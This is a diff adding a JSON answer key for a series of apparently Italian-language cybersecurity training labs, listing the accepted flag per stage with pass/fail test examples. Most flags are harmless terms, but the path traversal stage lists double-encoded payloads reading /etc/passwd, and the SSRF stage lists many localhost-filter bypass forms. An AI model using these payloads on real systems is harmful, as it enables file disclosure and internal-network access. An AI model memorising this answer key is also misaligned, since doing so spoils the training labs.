@@ -1,0 +1,317 @@
+{
+  "_readme": [
+    "Risposte accettate dalle flag dei lab di src/index.html, per id dello stage e nell'ordine delle domande.",
+    "Dopo ogni modifica: node tools/build_flags.js (rigenera src/flags.js, che contiene solo hash, e prova gli esempi).",
+    "Maiuscole/minuscole e spazi in piu' non contano; la forma FLAG{...} e' obbligatoria.",
+    "accept: risposte accettate, la prima e' quella di riferimento.",
+    "rule: flag di payload, vale qualunque valore che funziona davvero sul lab (paragrafo 'Verifica della risposta' del PDF).",
+    "  letters+suffix: una o piu' lettere seguite da suffix.",
+    "  traversal: dopo UNA decodifica percent niente '../'; dopo DUE, cartella di partenza profonda depth + valore = target.",
+    "  ssrf-local: schema http (porta vuota o 80); host numerico (anche 127.1, 2130706433, 0x7f.1) scritto in una forma",
+    "    non in deny, che porta alla macchina: 127.0.0.0/8, 0.0.0.0 o un indirizzo in self (misurato: Require local",
+    "    accetta anche le connessioni del server verso un suo indirizzo). I nomi di host non valgono: dipendono dal DNS.",
+    "    Dopo UNA decodifica il percorso non contiene ancora path, dopo DUE e' path.",
+    "pass/fail: esempi provati a ogni build, oltre ai riferimenti di tutte le flag."
+  ],
+  "signal-in-the-noise": [
+    {"accept":["FLAG{shadowreg99-proton-mail}"]},
+    {"accept":["FLAG{cdn-nwtraders-status-net}"]},
+    {"accept":["FLAG{graphite-stealer}"]}
+  ],
+  "map-the-adversary": [
+    {"accept":["FLAG{T1566.001}"]},
+    {"accept":["FLAG{T1547.001}"]},
+    {"accept":["FLAG{APT-GRAPHITE}"]}
+  ],
+  "from-data-to-decision": [
+    {"accept":["FLAG{stix-domain-name-cdn-nwtraders-status-net}"]},
+    {"accept":["FLAG{HIGH}"]}
+  ],
+  "the-alert-queue": [
+    {"accept":["FLAG{ALERT-00417}"]},
+    {"accept":["FLAG{svc-backup-eu}"]},
+    {"accept":["FLAG{powershell.exe-encoded-cmd}"]}
+  ],
+  "patient-zero": [
+    {"accept":["FLAG{CVE-2023-21554}"]},
+    {"accept":["FLAG{WKS-FIN-114}"]},
+    {"accept":["FLAG{update-riverstone-cdn-net}"]}
+  ],
+  "first-contact": [
+    {"accept":["FLAG{CVE-2016-6515}"]},
+    {
+      "accept": [
+        "FLAG{AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H}",
+        "FLAG{CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H}",
+        "FLAG{CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H}"
+      ],
+      "pass": ["flag{cvss:3.1/av:n/ac:l/pr:n/ui:n/s:u/c:n/i:n/a:h}"],
+      "fail": ["FLAG{AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:N/A:H}","AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H"]
+    },
+    {"accept":["FLAG{CVE-2016-1546}"]},
+    {
+      "accept": [
+        "FLAG{AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:N/A:H}",
+        "FLAG{CVSS:3.0/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:N/A:H}",
+        "FLAG{CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:N/A:H}"
+      ],
+      "fail": ["FLAG{AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H}"]
+    },
+    {
+      "accept": ["FLAG{7.5}","FLAG{7,5}"],
+      "fail": ["FLAG{5.9}","FLAG{7}"]
+    }
+  ],
+  "by-the-book": [
+    {"accept":["FLAG{ECDSA-SHA2-NISTP256}"]},
+    {"accept":["FLAG{NO-TLS}"]},
+    {"accept":["FLAG{X-FRAME-OPTIONS}"]},
+    {"accept":["FLAG{SERVER-STATUS}","FLAG{/SERVER-STATUS}"]},
+    {
+      "accept": [
+        "FLAG{SC}",
+        "FLAG{SYSTEM-AND-COMMUNICATIONS-PROTECTION}",
+        "FLAG{SYSTEM AND COMMUNICATIONS PROTECTION}"
+      ],
+      "fail": ["FLAG{SI}","FLAG{SYSTEM-AND-INFORMATION-INTEGRITY}","FLAG{SYSTEM AND INFORMATION INTEGRITY}"]
+    }
+  ],
+  "risk-language": [
+    {"accept":["FLAG{5.7.17}"]},
+    {"accept":["FLAG{CVE-2017-3599}"]},
+    {"accept":["FLAG{ROOT}"]},
+    {
+      "accept": [
+        "FLAG{EMPTY-ROOT-PASSWORD}",
+        "FLAG{ROOT-SENZA-PASSWORD}",
+        "FLAG{ACCOUNT-ROOT-SENZA-PASSWORD}",
+        "FLAG{EMPTY ROOT PASSWORD}",
+        "FLAG{ROOT SENZA PASSWORD}",
+        "FLAG{ACCOUNT ROOT SENZA PASSWORD}"
+      ],
+      "fail": ["FLAG{ROOT}","FLAG{CVE-2017-3599}"]
+    }
+  ],
+  "the-toolbox": [
+    {"accept":["FLAG{TOOLKIT-VERIFIED}"]},
+    {"accept":["FLAG{ZEPHYRION-STATUS}"]}
+  ],
+  "the-spare-copy": [
+    {"accept":["FLAG{/legacy-build/}","FLAG{/legacy-build}","FLAG{legacy-build/}","FLAG{legacy-build}"]},
+    {"accept":["FLAG{catalog-connector.php.bak}"]},
+    {"accept":["FLAG{Catal0g_RO_2024!}"]},
+    {"accept":["FLAG{READ-ONLY}"]}
+  ],
+  "beyond-the-folder": [
+    {
+      "rule": "traversal",
+      "reference": "FLAG{..%252f..%252f..%252fetc/passwd}",
+      "depth": 3,
+      "target": "/etc/passwd",
+      "pass": [
+        "FLAG{%252e%252e%252f%252e%252e%252f%252e%252e%252fetc%252fpasswd}",
+        "FLAG{..%252F..%252F..%252Fetc%252Fpasswd}",
+        "FLAG{..%252f..%252f..%252f..%252f..%252fetc/passwd}",
+        "FLAG{.%252e%252f..%252f..%252fetc/passwd}"
+      ],
+      "fail": [
+        "FLAG{../../../etc/passwd}",
+        "FLAG{..%2f..%2f..%2fetc/passwd}",
+        "FLAG{..%252f..%252fetc/passwd}",
+        "FLAG{/etc/passwd}",
+        "FLAG{%252fetc%252fpasswd}",
+        "FLAG{..%252f..%252f..%252fetc/shadow}",
+        "FLAG{..%252f..%2f..%252fetc/passwd}"
+      ]
+    },
+    {"accept":["FLAG{www-data}"]},
+    {"accept":["FLAG{INTEGRITY}"]}
+  ],
+  "by-proxy": [
+    {
+      "rule": "ssrf-local",
+      "reference": "FLAG{http://127.1/magazzino-%2569nterno}",
+      "path": "/magazzino-interno",
+      "deny": ["127.0.0.1","localhost","::1"],
+      "self": ["203.0.113.10"],
+      "pass": [
+        "FLAG{http://127.0.1/magazz%2569no-interno}",
+        "FLAG{http://2130706433/magazzino-inter%256eo}",
+        "FLAG{http://0177.0.0.1/%256dagazzino-interno}",
+        "FLAG{http://127.0.0.2/magazzino-%2569nterno}",
+        "FLAG{http://127.1:80/magazzino-%2569nterno/}",
+        "FLAG{http%3a%2f%2f127.1%2fmagazzino-%2569nterno}",
+        "FLAG{http://0/magazzino-%2569nterno}",
+        "FLAG{http://0.0.0.0/magazzino-%2569nterno}",
+        "FLAG{http://203.0.113.10/magazzino-%2569nterno}",
+        "FLAG{http://3405803786/magazzino-%2569nterno}",
+        "FLAG{http://0x7f.1/magazzino-%2569nterno}",
+        "FLAG{http://127.0.0.1./magazzino-%2569nterno}",
+        "FLAG{http://x@127.1/magazzino-%2569nterno?q=1}"
+      ],
+      "fail": [
+        "FLAG{http://127.0.0.1/magazzino-%2569nterno}",
+        "FLAG{http://localhost/magazzino-%2569nterno}",
+        "FLAG{http://[::1]/magazzino-%2569nterno}",
+        "FLAG{http://127.1/magazzino-interno}",
+        "FLAG{http://127.1/magazzino-%69nterno}",
+        "FLAG{https://127.1/magazzino-%2569nterno}",
+        "FLAG{http://127.1:8080/magazzino-%2569nterno}",
+        "FLAG{http://127.1/%252fmagazzino-interno}",
+        "FLAG{http://10.0.0.1/magazzino-%2569nterno}",
+        "FLAG{http://1.0.0.127/magazzino-%2569nterno}",
+        "FLAG{http://203.0.113.10/magazzino-interno}",
+        "FLAG{http://meridian-web01/magazzino-%2569nterno}",
+        "FLAG{http://127.1/magazzino-%2569nterno-bis}"
+      ]
+    },
+    {"accept":["FLAG{sk_stock_7f3a9c2b}"]},
+    {"accept":["FLAG{AVAILABILITY}"]}
+  ],
+  "hidden-message": [
+    {
+      "rule": "letters+suffix",
+      "reference": "FLAG{GPOST}",
+      "suffix": "POST",
+      "pass": ["FLAG{XPOST}","flag{gpost}","FLAG{ABCPOST}"],
+      "fail": ["FLAG{POST}","FLAG{G POST}","FLAG{1POST}","FLAG{GPOS}","FLAG{GGET}","GPOST"]
+    },
+    {"accept":["FLAG{Apache/2.4.18 (Ubuntu)}"]},
+    {"accept":["FLAG{INTEGRITY}"]}
+  ],
+  "blind-courier": [
+    {"accept":["FLAG{/etc/meridian/node-id}"]},
+    {"accept":["FLAG{203.0.113.10}"]},
+    {"accept":["FLAG{meridian-web01}"]}
+  ],
+  "breaking-in": [
+    {"accept":["FLAG{password}"]},
+    {"accept":["FLAG{search}"]},
+    {"accept":["FLAG{DIRECTORY-LISTING}"]}
+  ],
+  "write-your-own-playbook": [
+    {"accept":["FLAG{DEBUG-MODE-ON}"]},
+    {"accept":["FLAG{BASE64}"]},
+    {"accept":["FLAG{ACCESS-GRANTED}"]}
+  ],
+  "the-engagement": [
+    {"accept":["FLAG{AUTHORISATION}"]},
+    {"accept":["FLAG{8.8}"]},
+    {"accept":["FLAG{IMPACT}"]}
+  ],
+  "the-long-game": [
+    {"accept":["FLAG{DCSYNC}"]},
+    {"accept":["FLAG{svc-backup-2019}"]},
+    {"accept":["FLAG{50}"]}
+  ],
+  "the-human-firewall": [
+    {"accept":["FLAG{IT-PASSWORD-RESET}"]},
+    {"accept":["FLAG{FINANCE-SSO}"]},
+    {"accept":["FLAG{EXPENSE-PORTAL}"]}
+  ],
+  "beyond-it": [
+    {"accept":["FLAG{MODBUS}"]},
+    {"accept":["FLAG{BANNER-GRAB}"]},
+    {"accept":["FLAG{SEGMENT-VLAN}"]}
+  ],
+  "app-layer": [
+    {"accept":["FLAG{BOLA}"]},
+    {"accept":["FLAG{NONE}"]},
+    {"accept":["FLAG{SQL-INJECTION}"]}
+  ],
+  "inside-domain": [
+    {"accept":["FLAG{KERBEROASTING}"]},
+    {"accept":["FLAG{ESC1}"]},
+    {"accept":["FLAG{PASS-THE-HASH}"]}
+  ],
+  "someone-elses-computer": [
+    {"accept":["FLAG{AKIA}"]},
+    {"accept":["FLAG{169.254.169.254}"]},
+    {"accept":["FLAG{ATTACH-USER-POLICY}"]}
+  ],
+  "threat-led": [
+    {"accept":["FLAG{TIBER-EU}"]},
+    {"accept":["FLAG{TWO}"]},
+    {"accept":["FLAG{WHITE-TEAM}"]}
+  ],
+  "the-evidence-trail": [
+    {"accept":["FLAG{A.5.15}"]},
+    {"accept":["FLAG{j.alder-fin-ops}"]},
+    {"accept":["FLAG{MINOR}"]}
+  ],
+  "the-surveillance-audit": [
+    {"accept":["FLAG{A.5.18}"]},
+    {"accept":["FLAG{MAJOR}"]},
+    {"accept":["FLAG{CLAUSE-4.3}"]}
+  ],
+  "the-new-regulation": [
+    {"accept":["FLAG{ART-12}"]},
+    {"accept":["FLAG{MARKETING-EMAIL-LIST}"]},
+    {"accept":["FLAG{72H}"]}
+  ],
+  "the-new-customer-app": [
+    {"accept":["FLAG{PROFILING-FOR-PERSONALISED-OFFERS}"]},
+    {"accept":["FLAG{OPT-IN-PSEUDONYMISATION}"]},
+    {"accept":["FLAG{LEGITIMATE-INTEREST}"]}
+  ],
+  "the-phishing-awareness-session": [
+    {"accept":["FLAG{TECHNICAL-JARGON-SLIDE}"]},
+    {"accept":["FLAG{LIVE-POLL-QUIZ}"]},
+    {"accept":["FLAG{PHISHING-CLICK-RATE-DROP}"]}
+  ],
+  "the-certification-bootcamp": [
+    {"accept":["FLAG{WEB-APP-DOMAIN-GAP}"]},
+    {"accept":["FLAG{DVWA-STYLE-CYBER-RANGE-LAB}"]},
+    {"accept":["FLAG{80-PERCENT}"]}
+  ],
+  "the-hardening-checklist": [
+    {"accept":["FLAG{PORT-23-TELNET}"]},
+    {"accept":["FLAG{CVE-2024-6387}"]},
+    {"accept":["FLAG{ZERO-HIGH-FINDINGS}"]}
+  ],
+  "the-waf-rollout": [
+    {"accept":["FLAG{API-WEBHOOK-FALSE-POSITIVE}"]},
+    {"accept":["FLAG{SQLI-UNION-SELECT}"]},
+    {"accept":["FLAG{P95-LATENCY-UNDER-50MS}"]}
+  ],
+  "the-sample-vault": [
+    {"accept":["FLAG{SYSHEALTHCHECK-TASK}"]},
+    {"accept":["FLAG{GRIDSTATUS-UPDATES-NET}"]},
+    {"accept":["FLAG{COBALT-LOADER}"]}
+  ],
+  "the-zero-day-clock": [
+    {"accept":["FLAG{MQTT-TOPIC-LEN-OVERFLOW}"]},
+    {"accept":["FLAG{CRITICAL-RCE}"]},
+    {"accept":["FLAG{90-DAY-DISCLOSURE}"]}
+  ],
+  "the-chain-of-custody": [
+    {"accept":["FLAG{SHA256-MATCH-VERIFIED}"]},
+    {"accept":["FLAG{WRITE-BLOCKER-LOG-CLEAN}"]},
+    {"accept":["FLAG{EVIDENCE-CUSTODIAN-SIGNATURE}"]}
+  ],
+  "the-exfiltration-timeline": [
+    {"accept":["FLAG{USB-SERIAL-7F3A91}"]},
+    {"accept":["FLAG{ARCHIVER-RUN-2331-PREFETCH}"]},
+    {"accept":["FLAG{PERSONALCLOUD-UPLOAD-DOMAIN}"]}
+  ],
+  "the-risk-register": [
+    {"accept":["FLAG{HMI-WORKSTATION-HIGH-RISK}"]},
+    {"accept":["FLAG{UNPATCHED-FIRMWARE}"]},
+    {"accept":["FLAG{RISK-LEVEL-CRITICAL}"]}
+  ],
+  "the-authorization-package": [
+    {"accept":["FLAG{MFA-NOT-ENFORCED}"]},
+    {"accept":["FLAG{RESIDUAL-RISK-MODERATE}"]},
+    {"accept":["FLAG{AUTHORIZE-WITH-CONDITIONS}"]}
+  ],
+  "the-reference-diagram": [
+    {"accept":["FLAG{OT-DMZ-ZONE}"]},
+    {"accept":["FLAG{MICRO-SEGMENTATION-FIREWALL}"]},
+    {"accept":["FLAG{LOGICAL-ARCHITECTURE-LAYER}"]}
+  ],
+  "the-steering-committee": [
+    {"accept":["FLAG{DIFFERENTIAL-PRIVACY-LAYER}"]},
+    {"accept":["FLAG{SCOPE-CUT-REALTIME-DASHBOARD}"]},
+    {"accept":["FLAG{ARCHITECTURE-BASELINE-APPROVED}"]}
+  ]
+}
